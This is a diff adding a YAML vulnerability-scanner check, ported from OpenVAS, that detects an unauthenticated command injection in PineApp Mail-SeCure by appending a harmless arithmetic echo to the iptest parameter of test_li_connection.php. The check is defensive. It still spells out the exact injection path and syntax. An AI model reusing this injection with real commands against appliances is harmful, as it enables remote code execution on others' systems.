@@ -1,0 +1,102 @@
+# PineApp Mail-SeCure test_li_connection.php command injection (no CVE; BID 61477)
+#
+# /admin/test_li_connection.php of PineApp Mail-SeCure puts the iptest parameter into a shell
+# command line without authentication, so "iptest=127.0.0.1;<command>" runs <command>, and its
+# output is returned in the page.
+#
+# Detection (QoD 97), port 7443 and others:
+#   1. GET / names PineApp (the landing page, as the original check requires).
+#   2. GET /admin/test_li_connection.php?actiontest=1&idtest=<digits>&iptest=127.0.0.1;
+#      echo NOCTIS$((a+b))Z with random a, b: the reply must contain NOCTIS<a+b>Z. The sum can
+#      only come from a shell, the literal request text cannot match.
+# The command only prints a marker; nothing is written on the target.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_pineapp_mailsecure_61477.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103748, GPL-2.0-only). Improvement over the NASL: an arithmetic
+# marker instead of `id`, so reflected input cannot match.
+uid: 97af0fcd-635b-4296-b669-e4a10cc4daaf
+name: "PineApp Mail-SeCure test_li_connection.php command injection"
+description: |
+  Detects the unauthenticated command injection in /admin/test_li_connection.php of PineApp
+  Mail-SeCure, which passes the iptest parameter to a shell and returns the command output.
+
+  The test first checks that the landing page identifies PineApp. It then appends a command to
+  the iptest value that prints a marker followed by the shell arithmetic sum of two random
+  numbers, and reports the vulnerability when the reply contains that sum, which only a shell
+  evaluating the parameter can produce. The command only prints text.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [pineapp, mail-secure, command-injection, rce, intrusive]
+services: [http, https]
+ports: [7443]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/61477"
+  # OpenVAS/Greenbone NASL 2013/gb_pineapp_mailsecure_61477.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ sum: "" + (a + b), marker: "NOCTIS" + (a + b) + "Z",
+         id: "" + rand_int(10000000, 99999999),
+         cmd: "echo%20NOCTIS%24%28%28" + a + "%2B" + b + "%29%29Z" }
+    store_as: q
+
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, body: null}
+
+  - id: init-exec
+    action: set_var
+    var_name: exec
+    var_value: {status: 0, body: null}
+
+  - id: landing
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: landing
+
+  - id: exec
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/admin/test_li_connection.php?actiontest=1&idtest={{q.id}}&iptest=127.0.0.1%3B{{q.cmd}}"
+    condition: 'landing.status > 0 && type_of(landing.body) == "string" && stridx(landing.body, "PineApp") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: exec
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(exec.body) == "string" { exec.body } else { "" };
+      #{ ok: exec.status == 200 && stridx(b, q.marker) >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "PineApp Mail-SeCure test_li_connection.php command injection"
+        description: "test_li_connection.php ran a command appended to the iptest parameter in a shell without authentication: the reply contained a shell arithmetic expansion of two random numbers, so an attacker can run arbitrary commands on the appliance."
+        remediation: "Apply the vendor update for PineApp Mail-SeCure, restrict the administration interface to trusted networks and retire the appliance if it is no longer supported."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "test_li_connection.php returned the computed marker {{q.marker}}"
+      stop: true
